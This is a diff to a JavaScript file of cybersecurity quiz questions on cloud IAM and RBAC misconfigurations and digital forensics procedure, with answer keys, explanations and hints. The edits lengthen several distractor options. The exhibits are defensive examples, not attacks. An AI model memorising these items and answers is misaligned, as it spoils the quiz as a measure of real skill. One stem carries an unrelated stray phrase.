+    options: ["StringLike does not support wildcards, so no workflow will match and every deployment will fail at once","Any workflow in any acme repo or branch can take the production role, not just payments on main","The sub claim is only sent by self-hosted runners, so GitHub-hosted jobs cannot assume the role","The condition needs an aud check instead of sub, because sub changes on every workflow run"],
     correct: 1, why: "repo:acme/* matches every repo and every ref. Pin the condition to repo:acme/payments:ref:refs/heads/main or a protected environment, and also check aud.",
     hint: "Which repos and branches match acme/*?"
   },
@@ -35187,7 +35190,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 4837, rank: 4, role: "cloud-security", topic: "Code Review: Cloud Security", difficulty: "EXPERT",
     exhibit: "apiVersion: rbac.authorization.k8s.io/v1\nkind: Role\nmetadata: { name: ci-deployer, namespace: payments }\nrules:\n- apiGroups: [\"\"]\n  resources: [\"configmaps\", \"secrets\"]\n  verbs: [\"get\", \"list\"]\n# CI only needs to read one configmap: app-settings",
     q: "The team says the CI role is safe because it is read-only. What is the security problem?",
-    options: ["list on secrets returns every secret's value in the namespace, including tokens and passwords","configmaps and secrets are in different API groups, so the rule will be rejected","get without watch causes CI to poll the API server and put heavy load on it","Read-only roles cannot be namespaced, so this Role applies across the whole cluster"],
+    options: ["list on secrets returns every secret's value in the namespace, including tokens and passwords","configmaps and secrets are in different API groups, so the rule will be rejected","get without watch causes CI to poll the API server and put heavy load on it","Read-only roles cannot be namespaced, so this Role applies across the whole cluster and every namespace"],
     correct: 0, why: "Reading secrets is not harmless: list returns their full contents. Grant get on the one configmap by resourceNames and nothing on secrets.",
     hint: "What does list return for secrets?"
   },
@@ -35441,7 +35444,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 4871, rank: 0, role: "digital-forensics", topic: "Story: Digital Forensics", difficulty: "BEGINNER",
     exhibit: "Officer Ruth seizes a laptop that is switched on and unlocked at a suspect's desk.\nA file named 'Accounts_REAL.xlsx' is open on screen, and a progress bar shows 'Secure delete: 34%'.\nHer checklist says: 'Photograph the scene.\nRecord the screen.\nDo not browse files.'\nThe battery shows 12%.",
     q: "What should Ruth prioritise?",
-    options: ["Close the spreadsheet to save its contents before the battery runs out","Photograph the screen and stop the wiping process in the least invasive way possible","Browse the folders quickly to find any other relevant files before they are gone","Pull the battery immediately, since switching off always preserves the evidence"],
+    options: ["Close the spreadsheet to save its contents before the battery runs out","Photograph the screen and stop the wiping process in the least invasive way possible","Browse the folders quickly to find any other relevant files before they are gone for good","Pull the battery immediately, since switching off always preserves the evidence"],
     correct: 1, why: "A secure delete in progress is actively destroying evidence. Document the screen first, then stop the deletion with minimal changes, noting every action and its time.",
     hint: "What is happening on screen right now?"
   },
@@ -35502,7 +35505,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 4879, rank: 0, role: "digital-forensics", topic: "Root Cause: Digital Forensics", difficulty: "BEGINNER",
     q: "The hash of the working image copy differs from the hash recorded at acquisition. What is the most likely root cause?",
-    options: ["Hashes can differ without change","Different tools always give different hashes","Mismatches are unimportant","The copy was altered or corrupted after acquisition"],
+    options: ["Hashes can differ without change","Different tools always give different hashes for the same file","Mismatches are unimportant","The copy was altered or corrupted after acquisition"],
     correct: 3, why: "A working copy hash that differs from the acquisition hash means the copy was altered or corrupted after acquisition.",
     hint: "Find the underlying cause, not the symptom."
   },
@@ -35547,7 +35550,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 4885, rank: 0, role: "digital-forensics", topic: "Remediation: Digital Forensics", difficulty: "BEGINNER",
     q: "Problem: Report and logs show different times for the same event. Which remediation is best?",
-    options: ["Round to the hour","Choose the earlier time","Include a time reference table","Ignore the difference"],
+    options: ["Round to the hour","Choose the earlier of the two times","Include a time reference table","Ignore the difference"],
     correct: 2, why: "Include a time reference table showing each source's clock offset so times can be reconciled.",
     hint: "Fix the cause, not only the symptom."
   },
@@ -35690,7 +35693,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 4904, rank: 1, role: "digital-forensics", topic: "Story: Digital Forensics", difficulty: "INTERMEDIATE",
     exhibit: "Examiner Paolo receives a phone with a chain of custody form:\n- 09:00 seized by PC Grant, bag 4471, sealed.\n- 11:30 received at station by Sgt Hale, bag 4471, seal intact.\n- 14:10 received at lab by Paolo, bag 4417, seal intact.\nThe phone inside matches the description, and nobody mentioned any problem.",
     q: "What should Paolo do before examining the phone?",
-    options: ["Record and query the bag number mismatch, since 4471 and 4417 are not the same","Start the examination, because the seals were intact at every handover point","Re-seal the phone in a new bag numbered 4471 so that the form is consistent","Ignore it, because transposed digits on forms are common and harmless"],
+    options: ["Record and query the bag number mismatch, since 4471 and 4417 are not the same","Start the examination, because the seals were intact at every handover point on the form","Re-seal the phone in a new bag numbered 4471 so that the form is consistent","Ignore it, because transposed digits on forms are common and harmless"],
     correct: 0, why: "The bag number changed between the station and the lab. The discrepancy must be documented and explained before work starts, or the evidence's integrity can be challenged.",
     hint: "Compare the bag numbers line by line."
   },
@@ -35736,7 +35739,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 4910, rank: 1, role: "digital-forensics", topic: "Red Flag: Digital Forensics", difficulty: "INTERMEDIATE",
     exhibit: "Evidence form: transfer 14 May 10:05, both signatures, bag seal number recorded\nLog review: no gaps; central collector hashes verified\nImaging log: 12 read errors documented, retry results and limitation in report\nAcquisition note: examiner browsed files on original laptop before imaging",
     q: "Maintenance window for the marketing team. Which entry in the exhibit is the strongest red flag?",
-    options: ["A fully signed and sealed transfer","Read errors documented in the report","Browsing the original before imaging","Complete logs with verified hashes"],
+    options: ["A fully signed and sealed transfer","Read errors documented in the final report","Browsing the original before imaging","Complete logs with verified hashes"],
     correct: 2, why: "Original altered. The other entries look routine.",
     hint: "Look for the entry that breaks normal practice."
   },
@@ -35841,7 +35844,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 4924, rank: 2, role: "digital-forensics", topic: "Code Review: Digital Forensics", difficulty: "ADVANCED",
     exhibit: "data = open(\"unallocated.bin\", \"rb\").read()\nstart = data.find(b\"\\xff\\xd8\\xff\")\nend = data.find(b\"\\xff\\xd9\", start)\nopen(\"recovered.jpg\", \"wb\").write(data[start:end + 2])\nprint(\"Recovered 1 image; carving complete\")",
     q: "A carving script reports that unallocated space held one JPEG. Why is that conclusion unsafe?",
-    options: ["JPEG files start with PNG headers in unallocated space, so the wrong signature is used","Reading the file in binary mode changes the line endings, so the image will be corrupt","find returns only the first match, so the script stops after one image and misses others","The end marker search starts at 0, so it may find an end marker before the start"],
+    options: ["JPEG files start with PNG headers in unallocated space, so the wrong signature is used by the script","Reading the file in binary mode changes the line endings, so the image will be corrupt","find returns only the first match, so the script stops after one image and misses others","The end marker search starts at 0, so it may find an end marker before the start"],
     correct: 2, why: "The script carves the first header only and never loops, so 'one image' reflects the code, not the evidence. Loop over every header, and note that fragmented files need more than header/footer carving.",
     hint: "How many matches does find return?"
   },
@@ -36080,7 +36083,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 4956, rank: 3, role: "digital-forensics", topic: "Story: Digital Forensics", difficulty: "EXPERT",
     exhibit: "Examiner Sana reviews a timeline from a compromised Linux server:\n- /var/log/auth.log: last entry 03:12, then nothing until 09:00\n- /var/log/syslog: entries every few minutes through the whole night\n- ~/.bash_history for root: empty, file modified 04:47\n- The server was running all night with normal cron jobs\nA colleague concludes: \"Nobody logged in between 03:12 and 09:00.\"",
     q: "Why is that conclusion unsafe?",
-    options: ["Syslog entries every few minutes show the server was under heavy load and dropped auth events","The gap in auth.log while syslog continued, and a history file emptied at 04:47, suggest log tampering","auth.log only records failed logins, so successful ones would never appear in it","Cron jobs write to auth.log, so the gap proves cron had stopped running overnight"],
+    options: ["Syslog entries every few minutes show the server was under heavy load and dropped auth events overnight","The gap in auth.log while syslog continued, and a history file emptied at 04:47, suggest log tampering","auth.log only records failed logins, so successful ones would never appear in it","Cron jobs write to auth.log, so the gap proves cron had stopped running overnight"],
     correct: 1, why: "If the server was running and logging elsewhere, a silent auth.log plus a root history file cleared mid-gap point to anti-forensics. Check rotation and other sources, but do not treat the gap as proof of no logins.",
     hint: "What else changed during the gap?"
   },
@@ -36108,7 +36111,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 4960, rank: 3, role: "digital-forensics", topic: "Root Cause: Digital Forensics", difficulty: "EXPERT",
     q: "In cross-examination, an expert could not explain a tool's method for carving files, and the evidence was weakened. What is the most likely root cause?",
-    options: ["Forensic tools are infallible, so the expert's answers did not matter","Courts rarely ask about methods, so the challenge was unusual","Experts need not explain tools, since vendors validate them","The examiner relied on tool output without understanding or validating it"],
+    options: ["Forensic tools are infallible, so the expert's answers about the method did not matter","Courts rarely ask about methods, so the challenge was unusual","Experts need not explain tools, since vendors validate them","The examiner relied on tool output without understanding or validating it"],
     correct: 3, why: "An expert must understand and be able to explain the tool's method; relying on output alone left the evidence open to challenge.",
     hint: "Find the underlying cause, not the symptom."
   },
@@ -36222,7 +36225,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 4975, rank: 4, role: "digital-forensics", topic: "Code Review: Digital Forensics", difficulty: "EXPERT",
     exhibit: "REM live response on a suspect Windows server\ncopy \\\\ir-share\\tools\\winpmem.exe C:\\Windows\\Temp\\\nC:\\Windows\\Temp\\winpmem.exe C:\\Windows\\Temp\\mem.raw\ncopy C:\\Windows\\Temp\\mem.raw \\\\ir-share\\case17\\",
     q: "A responder captures memory with these commands. What is the forensic problem?",
-    options: ["Memory should be captured after the disk image, so that the disk is not changed by the tool","The tool and a multi-gigabyte dump are written to the suspect's C: drive, overwriting disk evidence","The output is raw format, which cannot be hashed, so the capture cannot be verified","winpmem cannot run from Temp, so the capture will fail with an access denied error"],
+    options: ["Memory should be captured after the disk image, so that the disk is not changed by the memory capture tool","The tool and a multi-gigabyte dump are written to the suspect's C: drive, overwriting disk evidence","The output is raw format, which cannot be hashed, so the capture cannot be verified","winpmem cannot run from Temp, so the capture will fail with an access denied error"],
     correct: 1, why: "Writing to the evidence drive can overwrite deleted files and logs. Run the tool from external media and write the dump straight to external or network storage, then hash it.",
     hint: "Which drive do these commands write to?"
   },
